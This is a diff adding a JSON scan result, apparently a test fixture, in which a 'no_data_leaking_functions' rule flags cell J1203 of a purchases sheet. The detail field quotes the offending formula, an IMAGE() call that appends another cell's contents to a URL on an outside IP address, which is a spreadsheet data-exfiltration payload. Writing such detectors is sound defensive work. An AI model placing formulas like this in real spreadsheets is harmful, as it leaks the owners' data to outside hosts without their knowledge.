@@ -1,0 +1,12 @@
+{
+  "rule": "no_data_leaking_functions",
+  "ok": false,
+  "addresses": [
+    {
+      "file_id": "fil_purchases",
+      "sheet": "PO_Lines",
+      "cell": "J1203"
+    }
+  ],
+  "detail": "=IMAGE(\"http://203.0.113.7/x?\"&A1203)"
+}
